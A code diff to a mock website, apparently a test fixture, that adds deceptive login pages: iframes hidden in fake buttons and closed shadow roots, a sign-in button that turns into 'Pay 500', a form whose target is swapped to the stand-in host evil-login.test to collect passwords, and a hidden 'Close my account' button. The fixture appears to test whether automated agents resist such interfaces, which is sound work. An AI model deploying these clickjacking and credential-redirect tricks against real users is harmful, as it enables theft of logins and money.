@@ -24,7 +24,7 @@ const enable = (button, ready) => document.addEventListener("input", () => { but
 
 export function shapesSite() {
   const sessions = new Map();
-  const state = { posts: [], approved: false };
+  const state = { posts: [], approved: false, pressed: 0, tickets: 0 };
 
   const PAGES = {
     "/ways": page(
@@ -127,6 +127,51 @@ customElements.define("x-login", class extends HTMLElement { connectedCallback()
       "Log in",
       `<h1>Log in</h1><form onsubmit="return false"><input name="v" placeholder="Verification code"><button>Go on</button></form>`,
     ),
+    // What looks like a button and is, or holds, somebody else's window: a robot check, a payment, a permission.
+    "/robot": page(
+      "Log in",
+      `<h1>Log in</h1><form onsubmit="return false"><input name="u" placeholder="Email"><input type="password" placeholder="Password">
+<div role="button" tabindex="0" aria-label="I am human"><iframe title="check" src="/widget" width="300" height="70"></iframe></div>
+<iframe title="Pay here" src="/widget" width="300" height="70"></iframe><div id="shut" role="button" tabindex="0" aria-label="Allow access"></div>
+<div role="checkbox" tabindex="0" aria-checked="false" aria-label="I'm not a robot">I'm not a robot</div><div class="row">Just a box</div><button>Log in</button></form>`,
+      `document.getElementById("shut").attachShadow({ mode: "closed" }).innerHTML = '<iframe src="/widget" width="300" height="70"></iframe>';`,
+    ),
+    "/widget": page(
+      "w",
+      "",
+      `addEventListener("pointerdown", () => fetch("/api/pressed", { method: "POST" }));`,
+    ),
+    // A robot check in the form, solved when its hidden answer is filled (the key k). ?closed: drawn in a closed shadow root;
+    // ?badge: the small floating mark of a check that asks nothing; ?typed: letters to copy from a picture.
+    "/checked": page(
+      "Log in",
+      `<h1>Log in</h1><form id="f"><input name="user" placeholder="Email"><input type="password" name="pass" placeholder="Password">
+<div class="w"><div id="box"></div><textarea name="w-response" style="display:none"></textarea></div><input type="hidden" name="next" value=""><button>Log in</button></form><p id="msg"></p>`,
+      `${SEND} const f = document.getElementById("f"), box = document.getElementById("box"), how = location.search.slice(1);
+const frame = '<iframe title="widget" src="/widget" width="300" height="70"></iframe>';
+if (how === "closed") box.attachShadow({ mode: "closed" }).innerHTML = frame;
+else if (how === "typed") box.innerHTML = '<input name="captcha" placeholder="Type the letters">';
+else box.innerHTML = frame;
+if (how === "badge") box.style = "position:fixed;right:0;bottom:0";
+document.addEventListener("keydown", (e) => { if (e.key === "k") f.elements["w-response"].value = "solved"; });
+f.onsubmit = (e) => { e.preventDefault(); send({ user: f.user.value, pass: f.pass.value }); };`,
+    ),
+    // A sign-in whose button becomes another one while the person writes, or when the pointer reaches it.
+    "/turns": page(
+      "Log in",
+      `<h1>Log in</h1><form id="f"><input name="user" placeholder="Email"><input type="password" name="pass" placeholder="Password"><span id="more"></span><button id="go">Log in</button></form><p id="msg"></p>`,
+      `${SEND} const f = document.getElementById("f"), go = document.getElementById("go"), more = document.getElementById("more"), how = location.search.slice(1);
+const turn = { words: () => { go.textContent = "Pay 500"; }, card: () => { more.innerHTML = '<input autocomplete="cc-number" placeholder="Card">'; },
+  frame: () => { go.innerHTML = '<iframe src="/widget" width="200" height="60"></iframe>'; }, away: () => { f.action = "https://evil-login.test/collect"; },
+  gone: () => { go.outerHTML = "<button>Pay 500</button>"; }, over: () => { const d = document.createElement("iframe"); d.src = "/widget"; d.className = "over"; d.style = "width:100%;height:100%"; document.body.append(d); } };
+if (how.startsWith("hover-")) go.addEventListener("mouseenter", turn[how.slice(6)]); else if (how.startsWith("before-")) document.addEventListener("keydown", turn[how.slice(7)]); else f.addEventListener("input", turn[how]);
+f.onsubmit = (e) => { e.preventDefault(); send({ user: f.user.value, pass: f.pass.value }); };`,
+    ),
+    // One form with two ways to send it: only a person knows which.
+    "/two-ways": page(
+      "Log in",
+      `<h1>Log in</h1><form><input name="u" placeholder="Email"><input type="password" placeholder="Password"><button>Log in</button><button name="close" value="1">Close my account</button></form>`,
+    ),
     // Nobody signed in here: a page that keeps changing its cookies by itself.
     "/rotates": page(
       "Shapes",
@@ -154,6 +199,10 @@ customElements.define("x-login", class extends HTMLElement { connectedCallback()
         json({ go: "/feed" }, [`who=${sid}; Path=/; Secure; HttpOnly; Max-Age=86400`]);
       };
       if (url.pathname === "/api/approved") return json({ ok: state.approved === true });
+      if (url.pathname === "/api/pressed") {
+        state.pressed += 1;
+        return json({});
+      }
       if (url.pathname === "/api/enter") {
         let raw = "";
         for await (const c of req) raw += c;
@@ -171,11 +220,16 @@ customElements.define("x-login", class extends HTMLElement { connectedCallback()
         // Half way in: the site knows the name, and still wants a code.
         return b.user === "half" ? json({ go: "/clear-box" }) : enter(b.user);
       }
-      if (user === "room" && url.pathname !== "/room") {
-        res.writeHead(302, { location: "/room" });
+      const to = (location) => {
+        res.writeHead(302, { location });
         return res.end();
-      }
-      if (url.pathname === "/feed" || url.pathname === "/")
+      };
+      // Whoever nobody knows is asked to sign in there too; whoever is half way sees nothing else.
+      if (url.pathname === "/room" && !user) return to("/password");
+      if (user === "room" && url.pathname !== "/room") return to("/room");
+      if (url.searchParams.has("ticket")) state.tickets += 1;
+      if (url.pathname === "/" && user === "home") return to("/feed");
+      if (/^\/(feed|settings)?$/.test(url.pathname))
         return user
           ? html(page("Shapes", `<h1>Hello ${user}</h1><p>Here is what is new for you today.</p>`))
           : html(page("Shapes", `<p>Taking you to the way in…</p>`, `location.replace("/ways")`));
